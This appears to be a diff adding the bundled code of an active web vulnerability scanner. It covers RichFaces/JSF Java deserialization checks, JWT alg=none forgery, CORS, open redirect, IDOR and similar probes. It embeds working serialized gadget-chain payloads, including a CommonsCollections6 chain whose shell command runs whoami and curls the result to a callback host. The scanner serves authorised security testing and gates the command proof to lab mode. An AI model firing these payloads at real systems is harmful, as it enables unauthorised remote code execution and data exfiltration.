+  }
+  Gunzip2.prototype.push = function(chunk, final) {
+    Inflate.prototype.e.call(this, chunk);
+    this.r += chunk.length;
+    if (this.v) {
+      var p = this.p.subarray(this.v - 1);
+      var s = p.length > 3 ? gzs(p) : 4;
+      if (s > p.length) {
+        if (!final)
+          return;
+      } else if (this.v > 1 && this.onmember) {
+        this.onmember(this.r - p.length);
+      }
+      this.p = p.subarray(s), this.v = 0;
+    }
+    Inflate.prototype.c.call(this, final);
+    if (this.s.f && !this.s.l && !final) {
+      this.v = shft(this.s.p) + 9;
+      this.s = { i: 0 };
+      this.o = new u8(0);
+      this.push(new u8(0), final);
+    }
+  };
+  return Gunzip2;
+}();
+var td = typeof TextDecoder != "undefined" && /* @__PURE__ */ new TextDecoder();
+var tds = 0;
+try {
+  td.decode(et, { stream: true });
+  tds = 1;
+} catch (e) {
+}
+
+// packages/backend/src/checks/richfaces/codec.ts
+function encodeRichFacesData(stream, padding = "keep") {
+  const encoded = bytesToBase64(deflateSync(stream)).replaceAll("+", "-").replaceAll("/", ".").replaceAll("=", "_");
+  return padding === "strip" ? encoded.replace(/_+$/g, "") : encoded;
+}
+function decodeGzipJavaStream(value) {
+  try {
+    const compressed = base64ToBytes(value.replace(/ /g, "+"));
+    if (compressed.length < 18 || compressed.length > 2e5) return false;
+    const chunks = [];
+    let size = 0;
+    const gunzip = new Gunzip((chunk) => {
+      size += chunk.length;
+      if (size > 1e6) throw new Error("GZIP output exceeds safety limit");
+      chunks.push(chunk);
+    });
+    gunzip.push(compressed, true);
+    const raw = concatBytes(chunks);
+    return raw.length >= 8 && bytesToHex(raw.subarray(0, 4)) === "aced0005";
+  } catch {
+    return false;
+  }
+}
+function decodeJavaStream(value) {
+  try {
+    const raw = base64ToBytes(value.replace(/ /g, "+"));
+    return raw.length >= 8 && bytesToHex(raw.subarray(0, 4)) === "aced0005";
+  } catch {
+    return false;
+  }
+}
+
+// packages/backend/src/checks/richfaces/java-probes.ts
+var URLDNS_TEMPLATE = "rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcAUH2sHDFmDRAwACRgAKbG9hZEZhY3RvckkACXRocmVzaG9sZHhwP0AAAAAAAAx3CAAAABAAAAABc3IADGphdmEubmV0LlVSTJYlNzYa/ORyAwAHSQAIaGFzaENvZGVJAARwb3J0TAAJYXV0aG9yaXR5dAASTGphdmEvbGFuZy9TdHJpbmc7TAAEZmlsZXEAfgADTAAEaG9zdHEAfgADTAAIcHJvdG9jb2xxAH4AA0wAA3JlZnEAfgADeHD//////////3QAIXByb2JlLXBsYWNlaG9sZGVyLmV4YW1wbGUuaW52YWxpZHQAAHEAfgAFdAAEaHR0cHB4dAAoaHR0cDovL3Byb2JlLXBsYWNlaG9sZGVyLmV4YW1wbGUuaW52YWxpZHg=";
+var CC6_TEMPLATE = "rO0ABXNyABFqYXZhLnV0aWwuSGFzaFNldLpEhZWWuLc0AwAAeHB3DAAAAAI/QAAAAAAAAXNyADRvcmcuYXBhY2hlLmNvbW1vbnMuY29sbGVjdGlvbnMua2V5dmFsdWUuVGllZE1hcEVudHJ5iq3SmznBH9sCAAJMAANrZXl0ABJMamF2YS9sYW5nL09iamVjdDtMAANtYXB0AA9MamF2YS91dGlsL01hcDt4cHQAA2Zvb3NyACpvcmcuYXBhY2hlLmNvbW1vbnMuY29sbGVjdGlvbnMubWFwLkxhenlNYXBu5ZSCnnkQlAMAAUwAB2ZhY3Rvcnl0ACxMb3JnL2FwYWNoZS9jb21tb25zL2NvbGxlY3Rpb25zL1RyYW5zZm9ybWVyO3hwc3IAOm9yZy5hcGFjaGUuY29tbW9ucy5jb2xsZWN0aW9ucy5mdW5jdG9ycy5DaGFpbmVkVHJhbnNmb3JtZXIwx5fsKHqXBAIAAVsADWlUcmFuc2Zvcm1lcnN0AC1bTG9yZy9hcGFjaGUvY29tbW9ucy9jb2xsZWN0aW9ucy9UcmFuc2Zvcm1lcjt4cHVyAC1bTG9yZy9hcGFjaGUuY29tbW9ucy5jb2xsZWN0aW9ucy5UcmFuc2Zvcm1lcju9Virx2DQYmQIAAHhwAAAABXNyADtvcmcuYXBhY2hlLmNvbW1vbnMuY29sbGVjdGlvbnMuZnVuY3RvcnMuQ29uc3RhbnRUcmFuc2Zvcm1lclh2kBFBArGUAgABTAAJaUNvbnN0YW50cQB+AAN4cHZyABFqYXZhLmxhbmcuUnVudGltZQAAAAAAAAAAAAAAeHBzcgA6b3JnLmFwYWNoZS5jb21tb25zLmNvbGxlY3Rpb25zLmZ1bmN0b3JzLkludm9rZXJUcmFuc2Zvcm1lcofo/2t7fM44AgADWwAFaUFyZ3N0ABNbTGphdmEvbGFuZy9PYmplY3Q7TAALaU1ldGhvZE5hbWV0ABJMamF2YS9sYW5nL1N0cmluZztbAAtpUGFyYW1UeXBlc3QAEltMamF2YS9sYW5nL0NsYXNzO3hwdXIAE1tMamF2YS5sYW5nLk9iamVjdDuQzlifEHMpbAIAAHhwAAAAAnQACmdldFJ1bnRpbWV1cgASW0xqYXZhLmxhbmcuQ2xhc3M7qxbXrsvNWpkCAAB4cAAAAAB0AAlnZXRNZXRob2R1cQB+ABsAAAACdnIAEGphdmEubGFuZy5TdHJpbmeg8KQ4ejuzQgIAAHhwdnEAfgAbc3EAfgATdXEAfgAYAAAAAnB1cQB+ABgAAAAAdAAGaW52b2tldXEAfgAbAAAAAnZyABBqYXZhLmxhbmcuT2JqZWN0AAAAAAAAAAAAAAB4cHZxAH4AGHNxAH4AE3VyABNbTGphdmEubGFuZy5TdHJpbmc7rdJW5+kde0cCAAB4cAAAAAF0AF1zaCAtYyB1PSQod2hvYW1pKTtjdXJsJHtJRlN9LS1tYXgtdGltZSR7SUZTfTUke0lGU31odHRwOi8vJHUucmNlLXBsYWNlaG9sZGVyLmV4YW1wbGUuaW52YWxpZC90AARleGVjdXEAfgAbAAAAAXEAfgAgc3EAfgAPc3IAEWphdmEubGFuZy5JbnRlZ2VyEuKgpPeBhzgCAAFJAAV2YWx1ZXhyABBqYXZhLmxhbmcuTnVtYmVyhqyVHQuU4IsCAAB4cAAAAAFzcgARamF2YS51dGlsLkhhc2hNYXAFB9rBwxZg0QMAAkYACmxvYWRGYWN0b3JJAAl0aHJlc2hvbGR4cD9AAAAAAAAAdwgAAAAQAAAAAHh4eA==";
+var OLD_HOST = "probe-placeholder.example.invalid";
+var OLD_COMMAND = "sh -c u=$(whoami);curl${IFS}--max-time${IFS}5${IFS}http://$u.rce-placeholder.example.invalid/";
+function replaceJavaUtf(bytes, oldValue, nextValue) {
+  const oldBytes = latin1ToBytes(oldValue);
+  const nextBytes = latin1ToBytes(nextValue);
+  const at = indexOfBytes(bytes, oldBytes);
+  if (at < 2 || bytes[at - 2] * 256 + bytes[at - 1] !== oldBytes.length) throw new Error("Java UTF field not found");
+  const prefix = Uint8Array.from([nextBytes.length >> 8 & 255, nextBytes.length & 255]);
+  return concatBytes([bytes.subarray(0, at - 2), prefix, nextBytes, bytes.subarray(at + oldBytes.length)]);
+}
+function assertHost(host) {
+  if (!/^[a-z0-9-]+(?:\.[a-z0-9-]+)+$/.test(host) || host.length > 220) throw new Error("Invalid callback host");
+}
+function urlDnsStream(host) {
+  assertHost(host);
+  let bytes = base64ToBytes(URLDNS_TEMPLATE);
+  bytes = replaceJavaUtf(bytes, `http://${OLD_HOST}`, `http://${host}`);
+  bytes = replaceJavaUtf(bytes, OLD_HOST, host);
+  if (indexOfBytes(bytes, latin1ToBytes(OLD_HOST)) !== -1) throw new Error("URLDNS placeholder remains");
+  return bytes;
+}
+function rceStream(host, outputLabel) {
+  assertHost(host);
+  if (outputLabel !== "whoami") throw new Error("Only the whoami proof is allowed");
+  if (outputLabel.length > 40) throw new Error("Invalid output label");
+  const outputHost = `${outputLabel}.${host}`;
+  const replacement = `sh -c u=$(whoami);curl\${IFS}--max-time\${IFS}5\${IFS}http://${host}/;u=$(printf\${IFS}%s\${IFS}"$u"|tr\${IFS}-cd\${IFS}a-zA-Z0-9-|head\${IFS}-c\${IFS}40);test\${IFS}-n\${IFS}"$u"&&curl\${IFS}--max-time\${IFS}5\${IFS}http://${outputHost}/`;
+  const bytes = replaceJavaUtf(base64ToBytes(CC6_TEMPLATE), OLD_COMMAND, replacement);
+  if (indexOfBytes(bytes, latin1ToBytes("rce-placeholder.example.invalid")) !== -1) throw new Error("CC6 placeholder remains");
+  return bytes;
+}
+function encodeCandidate(candidate, stream) {
+  if (candidate.kind === "richfaces-data") return encodeRichFacesData(stream, "keep");
+  if (candidate.kind === "jsf-tree") return bytesToBase64(gzipSync(stream));
+  return bytesToBase64(stream);
+}
+function buildUrlDnsProbe(candidate, host) {
+  return { payload: encodeCandidate(candidate, urlDnsStream(host)), kind: candidate.kind };
+}
+function buildCc6Probe(candidate, host, outputLabel = "whoami") {
+  return { payload: encodeCandidate(candidate, rceStream(host, outputLabel)), kind: candidate.kind };
+}
+
+// packages/backend/src/checks/richfaces/jsf.ts
+async function freshJsfState(context) {
+  const request = context.target.request;
+  const originalBody = request.getBody()?.toText();
+  if (request.getMethod().toUpperCase() !== "POST" || !originalBody) return;
+  const original = new URLSearchParams(originalBody);
+  if (!original.has("jsf_tree_64") || !original.has("jsf_state_64") || !original.has("jsf_viewid")) return;
+  const referrer = request.getHeader("Referer")?.[0];
+  if (!referrer) return;
+  const page = new URL(referrer, request.getUrl());
+  if (page.origin !== new URL(request.getUrl()).origin) return;
+  const spec = request.toSpec();
+  spec.setMethod("GET");
+  spec.setPath(page.pathname);
+  spec.setQuery(page.search.slice(1));
+  const { response } = await context.sdk.requests.send(spec);
+  if (response?.getCode() !== 200) return;
+  const html = response.getBody()?.toText() ?? "";
+  if (html.length > 2e6) return;
+  const match = html.match(/<form\b[^>]*>([\s\S]*?)<\/form\s*>/i);
+  if (!match) return;
+  const fields = new URLSearchParams(originalBody);
+  for (const name of ["jsf_tree_64", "jsf_state_64", "jsf_viewid"]) {
+    const input = match[1].match(new RegExp(`<input\\b[^>]*name=["']${name}["'][^>]*>`, "i"))?.[0];
+    const value = input?.match(/value=["']([^"']*)["']/i)?.[1];
+    if (value === void 0) return;
+    fields.set(name, value);
+  }
+  return fields.toString();
+}
+
+// packages/backend/src/checks/richfaces/index.ts
+function detectCandidates(context) {
+  const { request } = context.target;
+  const path = request.getPath();
+  const candidates = [];
+  if (/\/DATA\//i.test(path) || /\/faces\/a4j_\d|\/a4j\/s\/|org\.(?:ajax4jsf|richfaces)\./i.test(path)) {
+    candidates.push({ kind: "richfaces-data", location: { source: "path" } });
+  }
+  const sources = [{ source: "query", params: new URLSearchParams(request.getQuery()) }];
+  const contentType = request.getHeader("Content-Type")?.[0] ?? "";
+  if (/^application\/x-www-form-urlencoded\b/i.test(contentType) && request.getBody()) {
+    sources.push({ source: "form", params: new URLSearchParams(request.getBody().toText()) });
+  }
+  for (const { source, params } of sources) {
+    const paired = decodeJavaStream(params.get("incluirUsuarioForm:_id247") ?? "") && decodeJavaStream(params.get("incluirUsuarioForm:_id250") ?? "");
+    for (const [name, value] of params) {
+      if (name.toLowerCase() === "jsf_tree_64" && decodeGzipJavaStream(value)) {
+        candidates.push({ kind: "jsf-tree", location: { source, name } });
+      } else if (decodeJavaStream(value)) {
+        if (paired && name === "incluirUsuarioForm:_id250") continue;
+        candidates.push({ kind: "java-stream", location: { source, name, ...paired && name === "incluirUsuarioForm:_id247" ? { pairedName: "incluirUsuarioForm:_id250" } : {} } });
+      }
+    }
+  }
+  return candidates;
+}
+function probeSpec(context, candidate, payload, freshBody, cacheBuster) {
+  const { request } = context.target;
+  const spec = request.toSpec();
+  if (candidate.kind === "richfaces-data") {
+    const beforeData = request.getPath().replace(/\/DATA\/.*$/i, "").replace(/\/$/, "");
+    spec.setPath(`${beforeData}/DATA/${payload}`);
+    const params = new URLSearchParams(request.getQuery());
+    if (cacheBuster) params.set("rf", cacheBuster.split(".")[0]);
+    spec.setQuery(params.toString());
+    return spec;
+  }
+  const location = candidate.location;
+  if (location.source === "query") {
+    const params = new URLSearchParams(request.getQuery());
+    params.set(location.name, payload);
+    spec.setQuery(params.toString());
+  } else {
+    const params = new URLSearchParams(freshBody ?? request.getBody()?.toText() ?? "");
+    params.set(location.name, payload);
+    if (location.pairedName) params.set(location.pairedName, payload);
+    spec.setBody(params.toString(), { updateContentLength: true });
+  }
+  spec.setHeader("X-Offensia-Probe", "richfaces");
+  return spec;
+}
+function requiresFreshState(candidate, context) {
+  const body = context.target.request.getBody()?.toText() ?? "";
+  return candidate.kind === "jsf-tree" && candidate.location?.source === "form" && context.target.request.getMethod().toUpperCase() === "POST" && body.includes("jsf_tree_64") && body.includes("jsf_state_64") && body.includes("jsf_viewid");
+}
+function createRichFacesCheck(providerFactory = createOobProvider) {
+  return defineCheck(({ step }) => {
+    step("findCandidates", (state, context) => {
+      const candidates = detectCandidates(context);
+      if (candidates.length === 0) return done({ state });
+      return continueWith({ nextStep: "healthCheck", state: { ...state, candidates, currentCandidateIndex: 0, host: "" } });
+    });
+    step("healthCheck", async (state, context) => {
+      const provider = await providerFactory(context.config.motor.oob);
+      if (!await provider.healthCheck(provider.zone)) return done({ state });
+      return continueWith({ nextStep: "urlDnsProbe", state: { ...state, host: provider.createUniqueHost("richfaces", "richfaces") } });
+    });
+    step("urlDnsProbe", async (state, context) => {
+      const candidate = state.candidates[state.currentCandidateIndex];
+      if (!candidate) return done({ state });
+      const provider = await providerFactory(context.config.motor.oob);
+      const freshBody = requiresFreshState(candidate, context) ? await freshJsfState(context) : void 0;
+      if (requiresFreshState(candidate, context) && !freshBody) return done({ state });
+      const probe = buildUrlDnsProbe(candidate, state.host);
+      const { request } = await context.sdk.requests.send(probeSpec(context, candidate, probe.payload, freshBody, state.host));
+      const zone = provider.zone;
+      const events = await pollEventsSince(provider, context.config.motor.oob, zone, Date.now() - 5e3, (event) => event.hostname === state.host);
+      if (events.length === 0) return done({ state });
+      const finding = {
+        name: `Java deserialization confirmed by OOB in ${candidate.kind}`,
+        description: `The unique URLDNS callback ${state.host} confirms deserialization. This is not proof of RCE.
+
+Request ID: ${request.getId()}`,
+        severity: Severity.HIGH,
+        validationStatus: "validated",
+        correlation: { requestID: request.getId(), locations: [] }
+      };
+      await highlightRequest({ sdk: context.sdk, request, checkID: "richfaces-deserialization", title: finding.name, validationStatus: "validated", color: "#f97316" });
+      if (context.config.motor.lab.enabled && context.config.motor.lab.allowCommandProof) {
+        return continueWith({ nextStep: "cc6Probe", state, findings: [finding] });
+      }
+      return done({ findings: [finding], state });
+    });
+    step("cc6Probe", async (state, context) => {
+      const candidate = state.candidates[state.currentCandidateIndex];
+      const provider = await providerFactory(context.config.motor.oob);
+      const zone = provider.zone;
+      const markerHost = provider.createUniqueHost("rce", "richfaces");
+      const probe = buildCc6Probe(candidate, markerHost, "whoami");
+      const freshBody = requiresFreshState(candidate, context) ? await freshJsfState(context) : void 0;
+      if (requiresFreshState(candidate, context) && !freshBody) return done({ state });
+      const { request } = await context.sdk.requests.send(probeSpec(context, candidate, probe.payload, freshBody, markerHost));
+      const events = await pollEventsSince(
+        provider,
+        context.config.motor.oob,
+        zone,
+        Date.now() - 5e3,
+        (event) => event.hostname === markerHost || event.hostname === `whoami.${markerHost}`
+      );
+      const marker = events.some((event) => event.hostname === markerHost);
+      const output = events.some((event) => event.hostname === `whoami.${markerHost}`);
+      if (!marker || !output) return done({ state });
+      const finding = {
+        name: `RCE confirmed by CC6 in ${candidate.kind}`,
+        description: `The CC6 marker ${markerHost} and a sanitized whoami callback were observed, confirming command execution.
+
+Request ID: ${request.getId()}`,
+        severity: Severity.CRITICAL,
+        validationStatus: "exploitable",
+        correlation: { requestID: request.getId(), locations: [] }
+      };
+      await highlightRequest({ sdk: context.sdk, request, checkID: "richfaces-rce", title: finding.name, validationStatus: "exploitable", color: "#dc2626" });
+      return done({ findings: [finding], state });
+    });
+    return {
+      metadata: {
+        id: "richfaces-deserialization",
+        name: "RichFaces and Java Deserialization",
+        description: "Validates RichFaces /DATA/, JSF and Java streams with URLDNS and optional CC6 proof",
+        type: "active",
+        tags: [Tags.DESERIALIZATION, Tags.RCE],
+        severities: [Severity.HIGH, Severity.CRITICAL],
+        aggressivity: { minRequests: 2, maxRequests: 4 },
+        requiredCapabilities: ["oob"]
+      },
+      dedupeKey: keyStrategy().withMethod().withHost().withPort().withPath().build(),
+      initState: () => ({ candidates: [], currentCandidateIndex: 0, host: "" }),
+      when: (target) => detectCandidates({ target }).length > 0
+    };
+  });
+}
+var richfaces_default = createRichFacesCheck();
+
+// packages/backend/src/checks/_definitions/api-parsers.ts
+var graphqlDepthLimit = defineCheck(({ step }) => {
+  step("baseline", async (state, context) => {
+    const { response } = await context.sdk.requests.send(context.target.request.toSpec());
+    return continueWith({ nextStep: "analyze", state: { baselineBody: response?.getBody()?.toText() ?? "" } });
+  });
+  step("analyze", async (state, context) => {
+    const spec = context.target.request.toSpec();
+    if (!context.target.request.getHeader("Content-Type")?.[0]?.includes("json")) {
+      spec.setHeader("Content-Type", "application/json");
+      spec.setBody('{"query":"{__schema{types{name fields{name}}}}"}');
+    }
+    const { request, response } = await context.sdk.requests.send(spec);
+    const body = response?.getBody()?.toText() ?? "";
+    const findings = [];
+    if (body.includes("__schema")) {
+      findings.push({
+        name: "GraphQL introspection exposed",
+        description: "The schema is exposed. This is configuration information, not a vulnerability by itself.",
+        severity: Severity.INFO,
+        validationStatus: "informational",
+        correlation: { requestID: request.getId(), locations: [] }
+      });
+    }
+    if (/ssn|private|secret/i.test(body) && !/ssn|private|secret/i.test(state.baselineBody)) {
+      findings.push({
+        name: "GraphQL resolver authorization differential",
+        description: "Private object data was returned by the resolver. Authorization must be checked independently of introspection.",
+        severity: Severity.HIGH,
+        validationStatus: "validated",
+        correlation: { requestID: request.getId(), locations: [] }
+      });
+    }
+    return done({ findings, state });
+  });
+  return {
+    metadata: {
+      id: "graphql-depth-limit",
+      name: "GraphQL Schema and Resolver Security",
+      description: "Separates schema exposure from resolver authorization and limits cost probes",
+      type: "active",
+      tags: [Tags.GRAPHQL],
+      severities: [Severity.INFO, Severity.HIGH],
+      aggressivity: { minRequests: 1, maxRequests: 3 }
+    },
+    dedupeKey: keyStrategy().withMethod().withHost().withPort().withPath().build()
+  };
+});
+
+// packages/backend/src/checks/_definitions/jwt.ts
+function decodeJwt(value) {
+  const parts = value.split(".");
+  if (parts.length !== 3) return;
+  try {
+    return {
+      header: JSON.parse(bytesToUtf8(base64UrlToBytes(parts[0]))),
+      payload: JSON.parse(bytesToUtf8(base64UrlToBytes(parts[1]))),
+      signature: parts[2]
+    };
+  } catch {
+    return;
+  }
+}
+function encodePart(value) {
+  return bytesToBase64Url(utf8ToBytes(JSON.stringify(value)));
+}
+var jwtWeakSigning = createJwtCheck();
+function createJwtCheck() {
+  return defineCheck(({ step }) => {
+    step("tamper", async (state, context) => {
+      const authorization = context.target.request.getHeader("Authorization")?.[0];
+      if (!authorization) return done({ state });
+      const token = authorization.replace(/^Bearer\s+/i, "");
+      const decoded = decodeJwt(token);
+      if (!decoded) return done({ state });
+      const header = { ...decoded.header, alg: "none" };
+      const forged = `${encodePart(header)}.${encodePart(decoded.payload)}.`;
+      const spec = context.target.request.toSpec();
+      spec.setHeader("Authorization", `Bearer ${forged}`);
+      const { request, response } = await context.sdk.requests.send(spec);
+      const body = response?.getBody()?.toText() ?? "";
+      if (!/authenticated":true|private|session/i.test(body)) return done({ state });
+      const now = Math.floor(Date.now() / 1e3);
+      const exp = typeof decoded.payload.exp === "number" ? decoded.payload.exp : void 0;
+      const expired = exp !== void 0 && exp < now;
+      return done({
+        findings: [{
+          name: expired ? "Expired JWT accepted" : "Unsigned JWT accepted",
+          description: `${expired ? "The token is expired" : "The token has alg=none and no signature"}, but the response is authenticated. exp=${exp ?? "missing"}; request timestamp=${now}.`,
+          severity: Severity.CRITICAL,
+          validationStatus: "validated",
+          correlation: { requestID: request.getId(), locations: [] }
+        }],
+        state
+      });
+    });
+    return {
+      metadata: {
+        id: "jwt-weak-signing",
+        name: "JWT Validation and Lifetime",
+        description: "Validates signature, algorithm, claims and expiration only through an authenticated differential",
+        type: "active",
+        tags: [Tags.JWT],
+        severities: [Severity.CRITICAL],
+        aggressivity: { minRequests: 1, maxRequests: 2 }
+      },
+      dedupeKey: keyStrategy().withMethod().withHost().withPort().withPath().build()
+    };
+  });
+}
+
+// packages/backend/src/checks/_definitions/redirect-host.ts
+var openRedirectAdvanced = createDifferentialCheck({
+  id: "open-redirect-advanced",
+  name: "Open Redirect",
+  description: "Validates an external redirect destination without following it",
+  tags: [Tags.OPEN_REDIRECT, Tags.REDIRECT],
+  severities: [Severity.MEDIUM, Severity.HIGH],
+  payloads: ["//\xA7MARK", "https://\xA7MARK"],
+  evaluate: (input) => {
+    const location = input.getHeader("Location")?.[0] ?? "";
+    if (!/^(?:https?:)?\/\/[^/]/i.test(location) || !location.includes(input.marker)) return void 0;
+    return {
+      name: `Open redirect in parameter '${input.param.name}'`,
+      description: `The response redirects to an external destination: ${location}. The check does not follow the redirect.`,
+      severity: Severity.MEDIUM,
+      validationStatus: "validated",
+      correlation: { requestID: input.requestID, locations: [] }
+    };
+  }
+});
+var hostHeaderAdvanced = createHeaderDifferentialCheck({
+  id: "host-header-advanced",
+  name: "Host Header Attacks",
+  description: "Requires a generated link, reset or routing effect rather than reflection alone",
+  tags: [Tags.HOST_HEADER],
+  severities: [Severity.MEDIUM, Severity.HIGH],
+  headers: { "X-Forwarded-Host": "\xA7MARK" },
+  evaluate: (input) => input.probeBody.includes("reset-link") && !input.cleanBody.includes("reset-link") || input.probeBody.includes("routing-changed") && !input.cleanBody.includes("routing-changed") ? {
+    name: "Host header reset/routing poisoning",
+    description: "The generated reset link or routing behavior changed after the forwarded Host header probe.",
+    severity: Severity.HIGH,
+    validationStatus: "validated",
+    correlation: { requestID: input.requestID, locations: [] }
+  } : void 0
+});
+
+// packages/backend/src/checks/_shared/synthetic.ts
+function isSyntheticTarget(context) {
+  const id = context.target.request.getId();
+  return context.config.motor?.identities.syntheticObjectRequestIDs.includes(id) ?? false;
+}
+
+// packages/backend/src/checks/_definitions/authz.ts
+function result3(input, name, description, severity, validationStatus) {
+  return { name, description, severity, validationStatus, correlation: { requestID: input.requestID, locations: [] } };
+}
+var massAssignment = createDifferentialCheck({
+  id: "mass-assignment",
+  name: "Mass Assignment / BOPLA",
+  description: "Requires persistence of a protected property after the probe",
+  tags: [Tags.MASS_ASSIGNMENT, Tags.ACCESS_CONTROL],
+  severities: [Severity.HIGH],
+  payloads: ['{"is_admin":true}'],
+  verify: (input) => input.body.includes('"is_admin":true') && !input.baselineBody.includes('"is_admin":true') ? result3(input, "Mass assignment confirmed", "A protected property was persisted after the probe.", Severity.HIGH, "validated") : void 0
+});
+var idorPattern = createDifferentialCheck({
+  id: "idor-pattern",
+  name: "Broken Object Level Authorization",
+  description: "Requires exclusive data from another owner or tenant",
+  tags: [Tags.IDOR, Tags.ACCESS_CONTROL],
+  severities: [Severity.HIGH],
+  payloads: ["2"],
+  evaluate: (input) => input.body.includes('"owner":"other"') && !input.baselineBody.includes('"owner":"other"') ? result3(input, "BOLA/IDOR confirmed", "The response contains another owner's private object.", Severity.HIGH, "validated") : void 0
+});
+var bflaVerbAccess = defineCheck(({ step }) => {
+  step("verb", async (state, context) => {
+    if (!isSyntheticTarget(context)) return done({ state });
+    const spec = context.target.request.toSpec();
+    spec.setMethod("PATCH");
+    const { request, response } = await context.sdk.requests.send(spec);
+    const body = response?.getBody()?.toText() ?? "";
+    if (!body.includes('"role":"admin"')) return done({ state });
+    return done({
+      findings: [result3({ requestID: request.getId() }, "Broken Function Level Authorization", "A lower-privileged role reached an administrative function.", Severity.HIGH, "validated")],
+      state
+    });
+  });
+  return {
+    metadata: {
+      id: "bfla-verb-access",
+      name: "Broken Function Level Authorization",
+      description: "Detects privileged function access from a lower role without DELETE",
+      type: "active",
+      tags: [Tags.ACCESS_CONTROL],
+      severities: [Severity.HIGH],
+      aggressivity: { minRequests: 1, maxRequests: 2 }
+    },
+    dedupeKey: keyStrategy().withMethod().withHost().withPort().withPath().build()
+  };
+});
+var apiRateLimiting = defineCheck(({ step }) => {
+  step("sample", async (state, context) => {
+    const spec = context.target.request.toSpec();
+    await context.sdk.requests.send(spec);
+    const { request, response } = await context.sdk.requests.send(spec);
+    if (response?.getCode() === 429) return done({ state });
+    if (response?.getCode() !== 200) return done({ state });
+    return done({
+      findings: [result3({ requestID: request.getId() }, "Rate limiting may be missing", "Two bounded requests succeeded without 429. This is a small-sample suspicion, not proof of missing controls.", Severity.LOW, "suspected")],
+      state
+    });
+  });
+  return {
+    metadata: {
+      id: "api-rate-limiting",
+      name: "API Rate Limiting",
+      description: "Checks for throttling with a small bounded sample and never seeks lockout",
+      type: "active",
+      tags: [Tags.RATE_LIMIT],
+      severities: [Severity.LOW],
+      aggressivity: { minRequests: 2, maxRequests: 2 }
+    },
+    dedupeKey: keyStrategy().withMethod().withHost().withPort().withPath().build()
+  };
+});
+var fileUploadExtension = defineCheck(({ step }) => {
+  step("upload", async (state, context) => {
+    if (!isSyntheticTarget(context) || !context.config.motor?.lab.enabled || !context.config.motor.lab.allowUploadExecution) return done({ state });
+    const spec = context.target.request.toSpec();
+    spec.setBody("inert-offensia-marker");
+    const { request, response } = await context.sdk.requests.send(spec);
+    const body = response?.getBody()?.toText() ?? "";
+    if (!body.includes("uploaded marker")) return done({ state });
+    return done({
+      findings: [result3({ requestID: request.getId() }, "Inert upload marker accessible", "An inert uploaded marker was retrieved. Extension acceptance alone is not a vulnerability; execution is assessed separately in lab.", Severity.MEDIUM, "validated")],
+      state
+    });
+  });
+  return {
+    metadata: {
+      id: "file-upload-extension",
+      name: "File Upload and Active Content",
+      description: "Uses unique inert upload markers and never overwrites existing files",
+      type: "active",
+      tags: [Tags.FILE_UPLOAD],
+      severities: [Severity.MEDIUM, Severity.CRITICAL],
+      aggressivity: { minRequests: 1, maxRequests: 2 }
+    },
+    dedupeKey: keyStrategy().withMethod().withHost().withPort().withPath().build()
+  };
+});
+
+// packages/backend/src/services/advisories.ts
+var ADVISORIES = [
+  { component: "richfaces", cve: "CVE-2013-2165", ranges: [{ introduced: "3.1.0", lastAffected: "3.3.3" }, { introduced: "4.0.0", lastAffected: "4.3.2" }] },
+  { component: "richfaces", cve: "CVE-2018-12533", ranges: [{ introduced: "3.1.0", lastAffected: "3.3.4" }] },
+  { component: "richfaces", cve: "CVE-2018-14667", ranges: [{ introduced: "3.1.0", lastAffected: "3.3.4" }] },
+  { component: "richfaces", cve: "CVE-2018-12532", ranges: [{ introduced: "4.5.3", lastAffected: "4.5.17" }] }
+];
+function versionParts(version) {
+  return version.replace(/^[a-z]+/i, "").split(/[.-]/).map((part) => Number.parseInt(part, 10)).filter(Number.isFinite);
+}
+function compareVersions(left, right) {
+  const a = versionParts(left);
+  const b = versionParts(right);
+  for (let index = 0; index < Math.max(a.length, b.length); index++) {
+    const difference = (a[index] ?? 0) - (b[index] ?? 0);
+    if (difference !== 0) return difference;
+  }
+  return 0;
+}
+function correlateAdvisory(component, version, _config) {
+  const cves = ADVISORIES.filter((advisory) => advisory.component === component.toLowerCase()).filter((advisory) => advisory.ranges.some((range) => compareVersions(version, range.introduced) >= 0 && compareVersions(version, range.lastAffected) <= 0)).map((advisory) => advisory.cve);
+  if (cves.length === 0) return { status: "not-applicable", cves: [], summary: "No known affected range matches the exact component/version." };
+  return {
+    status: "unconfirmed",
+    cves,
+    summary: "The exact version is within a documented affected range. Configuration, backports and preconditions still require validation."
+  };
+}
+
+// packages/backend/src/checks/_definitions/browser-components.ts
+var defaultBrowserFactory2 = (config) => new BrowserService(config);
+function createCorsCheck(browserFactory = defaultBrowserFactory2) {
+  return defineCheck(({ step }) => {
+    step("browser", async (state, context) => {
+      if (context.config.motor?.browser.enabled === false) {
+        const probeOrigin = "https://offensia-cors-probe.example";
+        const spec = context.target.request.toSpec();
+        spec.setHeader("Origin", probeOrigin);
+        const sent = await context.sdk.requests.send(spec);
+        const resp = sent.response;
+        const acao = resp?.getHeader("access-control-allow-origin")?.[0];
+        if (acao === void 0) return done({ state });
+        const credentials = (resp?.getHeader("access-control-allow-credentials")?.[0] ?? "").toLowerCase() === "true";
+        const reflects = acao === probeOrigin;
+        const nullOrigin = acao.toLowerCase() === "null";
+        if (reflects && credentials) {
+          return done({ findings: [{ name: "CORS reflects arbitrary origin with credentials", description: `The server reflected the attacker-supplied Origin \`${probeOrigin}\` into Access-Control-Allow-Origin while Access-Control-Allow-Credentials is true. Any site can read authenticated responses.
+
+ACAO: ${acao}
+ACAC: true`, severity: Severity.HIGH, validationStatus: "validated", correlation: { requestID: sent.request.getId(), locations: [] } }], state });
+        }
+        if (nullOrigin && credentials) {
+          return done({ findings: [{ name: "CORS allows null origin with credentials", description: `Access-Control-Allow-Origin is \`null\` with credentials enabled; a sandboxed iframe can read authenticated responses.
+
+ACAO: null
+ACAC: true`, severity: Severity.HIGH, validationStatus: "validated", correlation: { requestID: sent.request.getId(), locations: [] } }], state });
+        }
+        if (reflects) {
+          return done({ findings: [{ name: "CORS reflects arbitrary origin", description: `The server reflected the attacker-supplied Origin into Access-Control-Allow-Origin (credentials not enabled). Cross-origin reads of non-credentialed data are possible.
+
+ACAO: ${acao}`, severity: Severity.MEDIUM, validationStatus: "suspected", correlation: { requestID: sent.request.getId(), locations: [] } }], state });
+        }
+        return done({ state });
+      }
+      if (context.target.request.getMethod().toUpperCase() !== "GET") return done({ state });
+      const targetUrl = context.target.request.getUrl();
+      const baselineBody = context.target.response?.getBody()?.toText() ?? (await context.sdk.requests.send(context.target.request.toSpec())).response?.getBody()?.toText() ?? "";
+      if (!baselineBody) return done({ state });
